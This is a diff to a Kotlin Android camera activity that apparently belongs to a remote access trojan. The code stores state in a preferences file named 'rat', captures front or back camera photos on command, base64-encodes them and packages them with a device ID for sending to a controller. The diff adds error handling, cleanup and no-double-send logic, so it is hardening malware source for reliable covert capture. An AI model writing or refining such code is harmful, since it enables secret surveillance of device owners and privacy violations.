@@ -21,6 +21,11 @@ import java.io.ByteArrayOutputStream
 
 class CameraActivity : AppCompatActivity() {
     private var front = false
+    private var camera: CameraDevice? = null
+    private var session: CameraCaptureSession? = null
+    private var reader: ImageReader? = null
+    private var thread: HandlerThread? = null
+    private var resultSent = false
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -36,26 +41,27 @@ class CameraActivity : AppCompatActivity() {
     override fun onRequestPermissionsResult(requestCode: Int, permissions: Array<out String>, grantResults: IntArray) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
         if (requestCode == 100) doCapture()
-        else finish()
+        else sendResult(null)
     }
 
     private fun doCapture() {
-        val cm = getSystemService(Context.CAMERA_SERVICE) as CameraManager
-        val targetFacing = if (front) CameraCharacteristics.LENS_FACING_FRONT else CameraCharacteristics.LENS_FACING_BACK
-        val cameraId = cm.cameraIdList.firstOrNull {
-            cm.getCameraCharacteristics(it).get(CameraCharacteristics.LENS_FACING) == targetFacing
-        } ?: run { sendResult(null); return }
+        try {
+            val cm = getSystemService(Context.CAMERA_SERVICE) as CameraManager
+            val targetFacing = if (front) CameraCharacteristics.LENS_FACING_FRONT else CameraCharacteristics.LENS_FACING_BACK
+            val cameraId = cm.cameraIdList.firstOrNull {
+                cm.getCameraCharacteristics(it).get(CameraCharacteristics.LENS_FACING) == targetFacing
+            } ?: run { sendResult(null, "no front/back camera"); return }
 
-        val thread = HandlerThread("cam").also { it.start() }
-        val handler = Handler(thread.looper)
-        val chars = cm.getCameraCharacteristics(cameraId)
-        val sizes = chars.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
-        val size = sizes?.maxByOrNull { it.width * it.height } ?: run { sendResult(null); return }
-        val reader = ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
+            val chars = cm.getCameraCharacteristics(cameraId)
+            val sizes = chars.get(CameraCharacteristics.SCALER_STREAM_CONFIGURATION_MAP)?.getOutputSizes(ImageFormat.JPEG)
+            val size = sizes?.maxByOrNull { it.width * it.height } ?: run { sendResult(null, "no size"); return }
 
-        reader.setOnImageAvailableListener({ r ->
-            val img = r.acquireLatestImage()
-            if (img != null) {
+            reader = ImageReader.newInstance(size.width, size.height, ImageFormat.JPEG, 1)
+            thread = HandlerThread("cam").also { it.start() }
+            val handler = Handler(thread!!.looper)
+
+            reader!!.setOnImageAvailableListener({ r ->
+                val img = r.acquireLatestImage() ?: return@setOnImageAvailableListener
                 val buf = img.planes[0].buffer
                 val bytes = ByteArray(buf.remaining())
                 buf.get(bytes)
@@ -68,33 +74,47 @@ class CameraActivity : AppCompatActivity() {
                     val baos = ByteArrayOutputStream()
                     scaled.compress(Bitmap.CompressFormat.JPEG, 90, baos)
                     sendResult(Base64.encodeToString(baos.toByteArray(), Base64.NO_WRAP))
-                } else sendResult(null)
-            } else sendResult(null)
-            r.close()
-        }, handler)
-
-        try {
-            cm.openCamera(cameraId, object : CameraDevice.StateCallback() {
-                override fun onOpened(camera: CameraDevice) {
-                    val req = camera.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
-                    req.addTarget(reader.surface)
-                    camera.createCaptureSession(listOf(reader.surface), object : CameraCaptureSession.StateCallback() {
-                        override fun onConfigured(session: CameraCaptureSession) {
-                            session.capture(req.build(), null, handler)
-                        }
-                        override fun onConfigureFailed(session: CameraCaptureSession) { sendResult(null) }
-                    }, handler)
-                }
-                override fun onDisconnected(camera: CameraDevice) {}
-                override fun onError(camera: CameraDevice, error: Int) { sendResult(null) }
+                } else sendResult(null, "decode failed")
             }, handler)
+
+            // IMPORTANT: openCamera on MAIN thread (not handler)
+            cm.openCamera(cameraId, object : CameraDevice.StateCallback() {
+                override fun onOpened(cam: CameraDevice) {
+                    camera = cam
+                    try {
+                        val req = cam.createCaptureRequest(CameraDevice.TEMPLATE_STILL_CAPTURE)
+                        req.addTarget(reader!!.surface)
+                        cam.createCaptureSession(listOf(reader!!.surface), object : CameraCaptureSession.StateCallback() {
+                            override fun onConfigured(s: CameraCaptureSession) {
+                                session = s
+                                try {
+                                    s.capture(req.build(), null, handler)
+                                } catch (e: Exception) { sendResult(null, "capture: ${e.message}") }
+                            }
+                            override fun onConfigureFailed(s: CameraCaptureSession) {
+                                sendResult(null, "session failed")
+                            }
+                        }, handler)
+                    } catch (e: Exception) { sendResult(null, "req: ${e.message}") }
+                }
+                override fun onDisconnected(cam: CameraDevice) {}
+                override fun onError(cam: CameraDevice, error: Int) {
+                    sendResult(null, "camera error: $error")
+                }
+            }, null)  // ← main thread
         } catch (e: Exception) {
-            e.printStackTrace()
-            sendResult(null)
+            sendResult(null, "ex: ${e.message}")
         }
     }
 
-    private fun sendResult(b64: String?) {
+    private fun sendResult(b64: String?, errMsg: String? = null) {
+        if (resultSent) return
+        resultSent = true
+        try { session?.close() } catch (_: Exception) {}
+        try { camera?.close() } catch (_: Exception) {}
+        try { reader?.close() } catch (_: Exception) {}
+        try { thread?.quitSafely() } catch (_: Exception) {}
+
         val prefs = getSharedPreferences("rat", MODE_PRIVATE)
         val deviceId = prefs.getString("id", "unknown") ?: "unknown"
         CoroutineScope(Dispatchers.IO).launch {
@@ -102,7 +122,7 @@ class CameraActivity : AppCompatActivity() {
                 val payload = JSONObject().apply {
                     put("cmd", if (front) "camera_front" else "camera_back")
                     put("data", JSONObject().apply {
-                        if (b64 != null) put("image", b64) else put("error", "capture failed")
+                        if (b64 != null) put("image", b64) else put("error", errMsg ?: "capture failed")
                     })
                     put("created", System.currentTimeMillis())
                 }
